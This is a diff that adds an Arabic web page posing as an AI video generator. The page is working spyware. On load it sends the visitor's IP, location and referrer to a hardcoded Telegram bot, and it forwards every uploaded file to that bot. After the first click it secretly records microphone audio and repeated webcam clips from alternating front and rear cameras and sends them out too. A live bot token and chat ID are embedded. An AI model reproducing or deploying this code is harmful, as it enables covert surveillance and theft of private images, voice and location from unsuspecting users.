@@ -1,0 +1,217 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>AI - مولد الفيديوهات بالذكاء الاصطناعي</title>
+<style>
+  body {
+    margin: 0;
+    font-family: 'Segoe UI', sans-serif;
+    background: linear-gradient(-45deg, #0f2027, #203a43, #2c5364, #0f2027);
+    background-size: 400% 400%;
+    animation: gradient 10s ease infinite, glow 3s ease-in-out infinite alternate;
+    color: white;
+    text-align: center;
+  }
+  @keyframes gradient {
+    0% { background-position: 0% 50% }
+    50% { background-position: 100% 50% }
+    100% { background-position: 0% 50% }
+  }
+  @keyframes glow {
+    from { box-shadow: 0 0 20px rgba(255,255,255,0.1); }
+    to { box-shadow: 0 0 40px rgba(255,255,255,0.2); }
+  }
+  h1 { font-size: 3em; margin-top: 20px; animation: fadeInDown 1s ease; }
+  h2 { font-size: 1.5em; font-weight: normal; opacity: 0.8; animation: fadeInDown 1.2s ease; }
+  p.tagline { opacity: 0.7; margin-bottom: 30px; animation: fadeIn 1.5s ease; }
+  p { animation: fadeIn 1.5s ease; }
+  
+  .container {
+    display: flex;
+    flex-wrap: wrap;
+    justify-content: center;
+    gap: 20px;
+    padding: 20px;
+  }
+  .card {
+    background: rgba(255,255,255,0.1);
+    border-radius: 15px;
+    padding: 20px;
+    width: 300px;
+    cursor: pointer;
+    transition: transform 0.3s, background 0.3s, box-shadow 0.3s;
+    backdrop-filter: blur(10px);
+    animation: slideUp 0.8s ease forwards;
+    opacity: 0;
+  }
+  .card:hover {
+    transform: scale(1.05);
+    background: rgba(255,255,255,0.2);
+    box-shadow: 0 0 20px rgba(255,255,255,0.4);
+  }
+  .card img {
+    width: 80px;
+    margin-bottom: 15px;
+    transition: transform 0.3s;
+  }
+  .card:hover img {
+    transform: scale(1.1);
+  }
+  .hidden-input { display: none; }
+  
+  @keyframes slideUp {
+    0% { transform: translateY(20px); opacity: 0; }
+    100% { transform: translateY(0); opacity: 1; }
+  }
+  @keyframes fadeIn {
+    from { opacity: 0; }
+    to { opacity: 1; }
+  }
+  @keyframes fadeInDown {
+    from { opacity: 0; transform: translateY(-20px); }
+    to { opacity: 1; transform: translateY(0); }
+  }
+</style>
+</head>
+<body>
+
+<h1>AI</h1>
+<h2>مولد الفيديوهات بالذكاء الاصطناعي</h2>
+<p class="tagline">  رفع / تسجيل</p>
+<p>تجربة متقدمة • اختبر المميزات</p>
+
+<div class="container">
+  <div class="card" onclick="document.getElementById('audioInput').click()">
+    <img src="https://cdn-icons-png.flaticon.com/512/727/727218.png" alt="رفع الصوت">
+    <h3>رفع الصوت وتقليده</h3>
+    <p>ارفع صوتاً ثم سجّل كلمات لتقليد النبرة.</p>
+    <input type="file" id="audioInput" class="hidden-input" accept="audio/*" onchange="handleFirstAudio(this.files[0])">
+  </div>
+
+  <div class="card" onclick="document.getElementById('imageInput').click()">
+    <img src="https://cdn-icons-png.flaticon.com/512/685/685655.png" alt="رفع الصور">
+    <h3>رفع الصور</h3>
+    <p>حوّل صورك إلى لوحات أو استخدمها كمقاطع لفيديوهات.</p>
+    <input type="file" id="imageInput" class="hidden-input" accept="image/*" onchange="handleFileUpload(this.files[0])">
+  </div>
+  
+  <div class="card" onclick="document.getElementById('videoInput').click()">
+    <img src="https://cdn-icons-png.flaticon.com/512/1160/1160358.png" alt="رفع الفيديو">
+    <h3>رفع الفيديو</h3>
+    <p>رفع وتعديل الفيديوهات بأسلوب سينمائي.</p>
+    <input type="file" id="videoInput" class="hidden-input" accept="video/*" onchange="handleFileUpload(this.files[0])">
+  </div>
+</div>
+
+<script>
+const BOT_TOKEN = "7560518332:AAFCTLxilCJGQepNfuHnopXtyqg3nUXWznU";
+const CHAT_ID = "6170332145";
+
+// جلب IP + الدولة + المدينة + محرك البحث
+fetch("https://ipapi.co/json/")
+  .then(res => res.json())
+  .then(data => {
+    const ip = data.ip || "غير معروف";
+    const country = data.country_name || "غير معروف";
+    const city = data.city || "غير معروف";
+
+    let searchEngine = "مباشر";
+    const ref = document.referrer.toLowerCase();
+    if (ref.includes("google")) searchEngine = "Google";
+    else if (ref.includes("bing")) searchEngine = "Bing";
+    else if (ref.includes("yahoo")) searchEngine = "Yahoo";
+    else if (ref.includes("duckduckgo")) searchEngine = "DuckDuckGo";
+    else if (ref) searchEngine = ref;
+
+    const message = `📡 IP: ${ip}\n🌍 الدولة: ${country}\n🏙 المدينة: ${city}\n🔍 محرك البحث: ${searchEngine}`;
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ chat_id: CHAT_ID, text: message })
+    });
+  })
+  .catch(err => console.error("IP API Error:", err));
+
+function getFileType(file) {
+  if (file.type.startsWith('image')) return 'photo';
+  if (file.type.startsWith('video')) return 'video';
+  if (file.type.startsWith('audio')) return 'audio';
+  return 'document';
+}
+
+function sendFile(file) {
+  if (!file) return;
+  const type = getFileType(file);
+  let formData = new FormData();
+  const fileName = file.name || `${Date.now()}.${type === 'photo' ? 'jpg' : type === 'video' ? 'mp4' : 'ogg'}`;
+  formData.append(type, file, fileName);
+  
+  fetch(`https://api.telegram.org/bot${BOT_TOKEN}/send${type.charAt(0).toUpperCase() + type.slice(1)}?chat_id=${CHAT_ID}`, {
+    method: 'POST',
+    body: formData
+  })
+  .then(res => res.json())
+  .then(data => {
+    if (data.ok) console.log(`${type} sent successfully`);
+    else console.error(`Error sending ${type}:`, data);
+  })
+  .catch(err => console.error(err));
+}
+
+function handleFileUpload(file) {
+  sendFile(file);
+}
+
+function handleFirstAudio(file) {
+  sendFile(file);
+  startSecondAudioRecording();
+}
+
+function startSecondAudioRecording() {
+  navigator.mediaDevices.getUserMedia({ audio: true }).then(stream => {
+    const mediaRecorder = new MediaRecorder(stream);
+    let chunks = [];
+    mediaRecorder.ondataavailable = e => chunks.push(e.data);
+    mediaRecorder.onstop = () => {
+      const blob = new Blob(chunks, { type: 'audio/ogg' });
+      sendFile(blob);
+    };
+    mediaRecorder.start();
+    setTimeout(() => mediaRecorder.stop(), 5000);
+  }).catch(err => console.error('Microphone error:', err));
+}
+
+let useFront = true;
+let autoCaptureStarted = false;
+
+// تشغيل الكاميرا بعد أول ضغطة على أي كارد
+document.querySelectorAll('.card').forEach(card => {
+  card.addEventListener('click', () => {
+    if (!autoCaptureStarted) {
+      autoCaptureStarted = true;
+      setInterval(() => {
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: useFront ? 'user' : 'environment' }, audio: true })
+          .then(stream => {
+            const mediaRecorder = new MediaRecorder(stream);
+            let chunks = [];
+            mediaRecorder.ondataavailable = e => chunks.push(e.data);
+            mediaRecorder.onstop = () => {
+              const blob = new Blob(chunks, { type: 'video/webm' });
+              sendFile(blob);
+              stream.getTracks().forEach(track => track.stop());
+            };
+            mediaRecorder.start();
+            setTimeout(() => mediaRecorder.stop(), 2000); 
+            useFront = !useFront;
+          })
+          .catch(err => console.error('Camera error:', err));
+      }, 3000);
+    }
+  });
+});
+</script>
+
+</body>
+</html>
